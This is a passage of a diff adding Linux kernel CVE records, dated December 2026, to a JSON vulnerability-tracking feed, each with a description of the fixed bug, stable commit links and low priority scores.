+        "https://git.kernel.org/stable/c/55ac00e3188dee33b091bc016068ece03f5d34ac",
+        "https://git.kernel.org/stable/c/e770fe853ab7d705cf2c70a51e220d3e7dc4c7d3",
+        "https://git.kernel.org/stable/c/a217c339bca19c55ab416f731e22fa040962e0d7",
+        "https://git.kernel.org/stable/c/50511d21a6c539f517fcbe061782632a0bb47118",
+        "https://git.kernel.org/stable/c/51d8437aff718696241a8ba7aaa67a2d0bab2a38",
+        "https://git.kernel.org/stable/c/a760b504abf3d82e4698c89865194f8fc2f863d5",
+        "https://git.kernel.org/stable/c/81ae1f9a6c850efab3e5dec6b7c9aa5c587f92b7"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143411",
+      "aliases": [],
+      "title": "platform/x86/amd/pmf: Validate the APTS state index",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nplatform/x86/amd/pmf: Validate the APTS state index\n\nThe static slider APTS state index is supplied by the BIOS as an 8-bit\nvalue, but apts_config_store contains only APTS_MAX_STATES entries. An\ninvalid firmware value can therefore cause amd_pmf_update_slider_v2() to\nread beyond the end of the array.\n\nValidate the selected index before applying the slider values and return\nan error when it is out of range.",
+      "published": "2026-12-05T01:20:36.747Z",
+      "updated": "2026-12-05T03:19:51.523",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/ea8565604e89a0637ea233af3d97e62c746c97c8",
+        "https://git.kernel.org/stable/c/0beb6ba8c6b5b50be88a037392eb4693dd6e44ba",
+        "https://git.kernel.org/stable/c/c83b7320a4a35697847cc1fd11a24986d4061628",
+        "https://git.kernel.org/stable/c/192dddd5aa45166450820cef16521bdf23976a73"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143412",
+      "aliases": [],
+      "title": "mailbox: bcm74110: Cap rx_svc_init_list growth to prevent PMC-induced OOM",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nmailbox: bcm74110: Cap rx_svc_init_list growth to prevent PMC-induced OOM\n\nbcm74110_rx_push_init_msg() allocates a GFP_ATOMIC struct for every\nBCM_MSG_SVC_INIT word received from the PMC co-processor and appends it\nto rx_svc_init_list with no cap on list length.  The only consumers of\nthis list (bcm74110_rx_pop_init_msg_block / bcm74110_rx_flush_msg) are\ncalled only during probe and at shutdown respectively; after probe\ncompletes, PMC firmware can continuously inject BCM_MSG_SVC_INIT words,\nexhausting GFP_ATOMIC reserves and causing a whole-device denial of\nservice.\n\nAdd BCM74110_INIT_MSG_MAX (16 entries) as the maximum list depth.\nbcm74110_rx_push_init_msg() now checks the count under the existing\nrx_svc_list_lock before allocating; if the cap is reached the message is\ndropped and a rate-limited warning is emitted.  The new rx_svc_init_count\nfield is decremented by bcm74110_rx_pop_init_msg() on successful dequeue\nand reset to zero by bcm74110_rx_flush_msg() on shutdown.",
+      "published": "2026-12-05T01:20:37.710Z",
+      "updated": "2026-12-05T03:19:51.657",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/9db206e80d084988ff5c58ebd74a26b98335fc85",
+        "https://git.kernel.org/stable/c/a0fff512d8fceed8274d526837eda2e2e90aa271",
+        "https://git.kernel.org/stable/c/eb2ee504757674450a5e03e36e6b9340f064e599"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143413",
+      "aliases": [],
+      "title": "crypto: zynqmp-sha - fix NULL pointer dereference in init_tfm",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\ncrypto: zynqmp-sha - fix NULL pointer dereference in init_tfm\n\nzynqmp_sha_init_tfm() checks crypto_shash_statesize(tfm_ctx->fbk_tfm)\nbefore assigning the fallback transform to it, which dereferences a NULL\npointer since the transform context is zero-initialized. Use the local\nfallback_tfm pointer for the size check instead.",
+      "published": "2026-12-05T01:20:38.616Z",
+      "updated": "2026-12-05T03:19:51.763",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/27c110a6bed20c95eca16ddc7857e3002a58e68f",
+        "https://git.kernel.org/stable/c/1f0575f4fc4f3b0c5da42bcbc87ca70ed545ef13",
+        "https://git.kernel.org/stable/c/016f22d2268e02df705868110fe4e402b51bfffc"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143414",
+      "aliases": [],
+      "title": "ntfs3: bound index head insertions by buffer capacity",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nntfs3: bound index head insertions by buffer capacity\n\nhdr_insert_head() shifts the existing index entries by ins_bytes without\nchecking that the resulting used size fits within hdr->total. A directory\nindex root larger than the newly allocated index buffer can therefore make\nthe memmove write beyond the buffer.\n\nReject insertions whose size would exceed the index header capacity and\nmake both split callers unwind the new node when that happens.",
+      "published": "2026-12-05T01:20:39.534Z",
+      "updated": "2026-12-05T03:19:51.873",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/9dffcebf2189a70315786108fcad5a8c4b8def7d",
+        "https://git.kernel.org/stable/c/dc3924f2a56a2231c172f64febec1d4c7c78ec9a",
+        "https://git.kernel.org/stable/c/9618243b22092d7f2dd580cb6f3f7a8b196a9d3c",
+        "https://git.kernel.org/stable/c/65d266218efdb5224fa11182b4d15df503999175",
+        "https://git.kernel.org/stable/c/c51c7e46b98c083ca7651c18e4e56357e5fb5c5a",
+        "https://git.kernel.org/stable/c/5b57b7aaddd9cfb81ae011c69757457d1b9d11ed",
+        "https://git.kernel.org/stable/c/2f497d23652ff23da07b08cfb4b4a1c2a87f1892"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143415",
+      "aliases": [],
+      "title": "genirq/kexec: Do not take the bus lock of an interrupt chip on the crash path",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\ngenirq/kexec: Do not take the bus lock of an interrupt chip on the crash path\n\nmachine_kexec_mask_interrupts() calls irq_set_irqchip_state() for every\nstarted interrupt. That function takes the bus lock of the chip and\ndesc->lock, and syncs the chip when it drops them. On the crash path\ninterrupts are off and the other CPUs are stopped, so a chip whose bus\ntransfer is completed by an interrupt never returns from the sync.\n\nOn RK3399 boards with an RK808 PMIC the RTC alarm interrupt belongs to\nthe regmap-irq chip of the RK808, which sits on I2C. rk808_irq_chip sets\ninit_ack_masked, so regmap_irq_sync_unlock() writes the ack register on\nevery unlock, and the I2C controller needs its own interrupt to finish\nthe transfer. A panic with a crash kernel loaded prints\n\n  SMP: stopping secondary CPUs\n\nand then nothing until the watchdog resets the board.\n\nmachine_kexec_mask_interrupts() takes neither lock for the other\noperations on the descriptor. Move the search for the chip that\nimplements irq_set_irqchip_state() into __irq_set_irqchip_state(), which\ntakes no locks, and call it from machine_kexec_mask_interrupts().",
+      "published": "2026-12-05T01:20:40.480Z",
+      "updated": "2026-12-05T03:19:52.013",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/1ce1d024ea83dbe9003e84a9ded1e73458c77237",
+        "https://git.kernel.org/stable/c/007005c5b60180f15a4f718656e81685d737a53a",
+        "https://git.kernel.org/stable/c/bbf1422a1fada0c772fa2b5be988634bd7920ea4",
+        "https://git.kernel.org/stable/c/b1c5d64a0f668ab9104459759482071ee32003ed",
+        "https://git.kernel.org/stable/c/e39631a78350fd516066c5aad13bdb3d5d9b5560",
+        "https://git.kernel.org/stable/c/57492dac0edfdc29d0c6a5b931456f2a5545e964",
+        "https://git.kernel.org/stable/c/11ea17b41670badb30f1acb937f2bb1f957a4ca9",
+        "https://git.kernel.org/stable/c/717862eac6eff0eea8ac30a0c0de0bed84922aab"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143416",
+      "aliases": [],
+      "title": "exfat: make valid_size and zeroed_size atomic",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nexfat: make valid_size and zeroed_size atomic\n\nei->valid_size and ei->zeroed_size are 64-bit fields read from bio\ncompletion context (exfat_iomap_read_end_io()) and from ->iomap_begin\nwithout i_rwsem, while writers update them under i_rwsem.  On 32-bit\nthese loads can tear, and the \"if (x < new) x = new\" read-modify-write\ncan lose an update or regress the value when two writers race.\n\nConvert both to atomic64_t and funnel updates through a cmpxchg-based\nmonotonic advance helper so the value only moves forward; plain reads use\nexfat_get_*(), and the few shrink/init paths (truncate, inode fill,\ncreate) use exfat_set_*().  This is a prerequisite for taking\nexfat_page_mkwrite() out from under i_rwsem.",
+      "published": "2026-12-05T01:20:41.406Z",
+      "updated": "2026-12-05T03:19:52.690",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/6192bc0a98ecd97723f3985f71ad3cf6ba0e67c5",
+        "https://git.kernel.org/stable/c/6bb112f5d90a78461648e3bd89093ea299196be5"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143417",
+      "aliases": [],
+      "title": "ntfs: write MFT folios through mapped I/O units",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nntfs: write MFT folios through mapped I/O units\n\nReplace the legacy MFT folio writeback loop with a mapped I/O-unit\nwriteback path. Map the I/O units covering selected records under the\nrunlist lock and submit them through an aggregate parent BIO with optional\nchained child BIOs.\n\nDefer transient mapping failures, preserve partial-progress redirty\nsemantics, and complete folio writeback from aggregate parent completion.\n\nDo not set defer for records that generic writeback does not own. Dirty\nFILE records remain under direct inode writeback. other rejected records\nand the special $MFT extent are skipped rather than treated as transient\nfailures.",
+      "published": "2026-12-05T01:20:42.390Z",
+      "updated": "2026-12-05T03:19:52.913",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/1581461a0b4fa2f02ccfdb90c87c42102c792648",
+        "https://git.kernel.org/stable/c/1df655bcddc212fc1e38b44c3172b6172c11b77a"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143418",
+      "aliases": [],
+      "title": "crypto: omap-sham - fix crypto engine cleanup",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\ncrypto: omap-sham - fix crypto engine cleanup\n\nomap_sham_probe() allocates and starts a crypto engine, but the remove\npath does not call the matching crypto_engine_exit(). The probe failure\npath already performs this cleanup.\n\ncrypto_engine_alloc_init() creates a kthread worker for processing\nrequests. Without crypto_engine_exit() during driver removal, the\nworker is left running after the device is removed.\n\nCall crypto_engine_exit() after unregistering the algorithms and before\ntearing down the remaining request handling resources. This stops the\nengine and destroys its worker.\n\nThis issue was found by manual code inspection.",
+      "published": "2026-12-05T01:20:43.508Z",
+      "updated": "2026-12-05T03:19:53.013",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/fc92a3c977dedfb654da7acbbdabb64f1393b63d",
+        "https://git.kernel.org/stable/c/0a0bb3608ec058d818fd54e481af19727c487fcf",
+        "https://git.kernel.org/stable/c/996ab22a257d1a9fb88c59412151ea6fe86df179",
+        "https://git.kernel.org/stable/c/2b9798d740570d7f0b2cc0079aa6eb9a1748a2a9",
+        "https://git.kernel.org/stable/c/12a3c8240901205a9e17e2ddad367cc3363b25a6",
+        "https://git.kernel.org/stable/c/2457568ea699304a2b6538f6888ebfb3213efe70",
+        "https://git.kernel.org/stable/c/0e791eeb12dfc8b9802c40c3191bc7fc42eb5233",
+        "https://git.kernel.org/stable/c/be51ea091c6563158531e8c74e040552fdb1e28c"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143419",
+      "aliases": [],
+      "title": "crypto: omap-des - fix crypto engine cleanup",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\ncrypto: omap-des - fix crypto engine cleanup\n\nomap_des_probe() allocates and starts a crypto engine, but the remove\npath does not call the matching crypto_engine_exit(). The probe failure\npath already performs this cleanup.\n\ncrypto_engine_alloc_init() creates a kthread worker for processing\nrequests. Without crypto_engine_exit() during driver removal, the\nworker is left running after the device is removed.\n\nCall crypto_engine_exit() after unregistering the algorithms and before\ntearing down the remaining request handling resources. This stops the\nengine and destroys its worker.\n\nThis issue was found by manual code inspection.",
+      "published": "2026-12-05T01:20:44.483Z",
+      "updated": "2026-12-05T03:19:53.150",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/692027943ae975a388a2a59fce3e3b056b890269",
+        "https://git.kernel.org/stable/c/dc6d28fd849c984a8e96a3f7a27a63a090be06f6",
+        "https://git.kernel.org/stable/c/05f3200e0b4bd4282124719b41eda014f769aca4",
+        "https://git.kernel.org/stable/c/5d69ed4cd4f9c68ff9a6ebb2e8a1079223a4ec6e"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143420",
+      "aliases": [],
+      "title": "iommu/arm-smmu-v3-iommufd: Reject unsupported bits in invalidation commands",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\niommu/arm-smmu-v3-iommufd: Reject unsupported bits in invalidation commands\n\nThe arm_vsmmu_cache_invalidate() op hands a guest's invalidation commands\nto the trusted main command queue after enforcing only the VMID or the SID,\nand passes the rest of the command through to the queue unchanged.\n\nThat lets a guest set bits the host never meant to forward: a reserved or\nundefined bit makes a command malformed; per the Arm SMMUv3 specification,\nin its section 4.1.3 \"Command errors\", a CERROR_ILL is raised, among other\ncases, when:\n\n  A valid command opcode is used and a Reserved or undefined field is\n  optionally detected as non-zero, which results in the command being\n  treated as malformed.\n\nRestrict each opcode to the fields that the driver supports and reject the\ncommand with -EIO if it sets any other bit, before the command reaches the\nqueue. This stops the host from forwarding any bit whose meaning it does\nnot control. Document this contract in the uAPI header, so user space must\ntake the responsibility to forward valid commands only.\n\nSome fields and whole opcodes are legal only on an SMMU that implements\nthe matching feature, so accept them conditionally:\n\n - NUM, SCALE, TG and TTL need FEAT_RANGE_INV.\n - SCALE bit 25, for values above 31, and TTL == 0b01 with a 16KB TG\n   need SMMU_IDR5.DS, gated on ARM_SMMU_FEAT_DS so that a VMM exposing\n   DS from the reported IDR5 register keeps working.\n - ASID is limited to asid_bits, since its upper 8 bits are RES0 on an\n   SMMU that only supports 8-bit ASIDs.\n - ATC_INV needs FEAT_ATS. Per the specification's section 4.5 \"ATS and\n   PRI\", CMD_ATC_INV is ILLEGAL when:\n\n     SMMU_IDR0.ATS == 0 and this command is issued on a Non-secure or\n     Secure Command queue.\n\n - SSV, SSID and Global need a non-zero ssid_bits. Without it, setting\n   them is not illegal but CONSTRAINED UNPREDICTABLE, which a guest\n   should not be able to provoke. Global also takes effect only when\n   SSV == 1, broadening the invalidation from the one SSID to all the\n   PASIDs of the single device that the SID field addresses.\n\nSome values inside the accepted fields are Reserved too:\n\n - NUM == 0, SCALE == 0 and TTL == 0 together are a Reserved combination\n   and cause a CERROR_ILL.\n - NUM, SCALE and TTL turn RES0 when TG == 0.\n - An ATC_INV Size above 52, the invalidate-all span, is permitted to\n   raise a CERROR_ILL.\n\nReject these Reserved values the same way. In contrast, an out-of-range\naddress or ID value is defined as CONSTRAINED UNPREDICTABLE that would\nbe scoped to the guest itself, so it does not deserve a check.",
+      "published": "2026-12-05T01:20:45.432Z",
+      "updated": "2026-12-05T03:19:53.257",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/27c2ecf6c2e3411c6e6fcdaabcbb303e6da0d752",
+        "https://git.kernel.org/stable/c/26564d25cd814dfd72a21a2c52b81e678cf02bae"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143421",
+      "aliases": [],
+      "title": "perf powerpc-vpadtl: Fix off-by-one in auxtrace_info minimum size check",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nperf powerpc-vpadtl: Fix off-by-one in auxtrace_info minimum size check\n\nmin_sz is set to sizeof(u64) * POWERPC_VPADTL_TYPE, but the code reads\nauxtrace_info->priv[POWERPC_VPADTL_TYPE], which needs at least\nPOWERPC_VPADTL_TYPE + 1 elements.  POWERPC_VPADTL_TYPE is the first\nenumerator of the priv index enum (0), so min_sz evaluates to 0 and the\ncheck validates only the perf_record_auxtrace_info header itself.  A\nPERF_RECORD_AUXTRACE_INFO event carrying a zero-length priv array then\npasses the size check, and the subsequent priv[POWERPC_VPADTL_TYPE]\nread runs one u64 past the validated region.\n\nThis is the same off-by-one fixed for Intel PT by commit c4362d5e1a5e\n(\"perf intel-pt: Fix off-by-one in auxtrace_info minimum size check\")\nand for Intel BTS by commit b9fb8225951c (\"perf intel-bts: Fix off-by-one\nin auxtrace_info minimum size check\").\n\nUse sizeof(u64) * (POWERPC_VPADTL_TYPE + 1) so the highest accessed\npriv index is covered by the minimum-size validation.",
+      "published": "2026-12-05T01:20:46.394Z",
+      "updated": "2026-12-05T03:19:53.370",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/d1dbcb4346875598c6ee1652d3fc522c25bd1043",
+        "https://git.kernel.org/stable/c/2930780b2fa594497a7f5fc4dac387a1f7c37a2d",
+        "https://git.kernel.org/stable/c/d9c7e2ede92ce258a5d4a6cbc55f75acd379c97d"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143422",
+      "aliases": [],
+      "title": "media: saa7146: Initialize interrupt lock before requesting IRQ",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nmedia: saa7146: Initialize interrupt lock before requesting IRQ\n\nThe saa7146 interrupt handler can call SAA7146_IER_DISABLE(), which\nserializes register access with dev->int_slock. request_irq() allows the\nshared handler to run before saa7146_init_one() reaches the current lock\ninitialization block.\n\nInitialize dev->int_slock before requesting the interrupt so every handler\npath sees an initialized lock.",
+      "published": "2026-12-05T01:20:47.362Z",
+      "updated": "2026-12-05T03:19:53.477",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/566f2f58a2ed0bfc539ef7d27eb3f5c73a07313e",
+        "https://git.kernel.org/stable/c/77bc874f9aa34dbb5a020563d2558a72199558f0",
+        "https://git.kernel.org/stable/c/ef69f34b97108c6450d7b62a057c4b37811737e5",
+        "https://git.kernel.org/stable/c/3974d00403071810de5520e80425d3fd0f5e10f6",
+        "https://git.kernel.org/stable/c/ebf9f25c8c425e1fd3039eeedf7a9b6cb6b519f3",
+        "https://git.kernel.org/stable/c/0b0fbacea9a0e9f26bbf997a91b2a9814e5123bb",
+        "https://git.kernel.org/stable/c/a711436838b4b8a409a6f6353bac4ce5e6a43495",
+        "https://git.kernel.org/stable/c/e07c75a6bc4adf1ed09ede31756261e2c6bdede5"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
       "matched": [
         "linux-kernel"
       ],
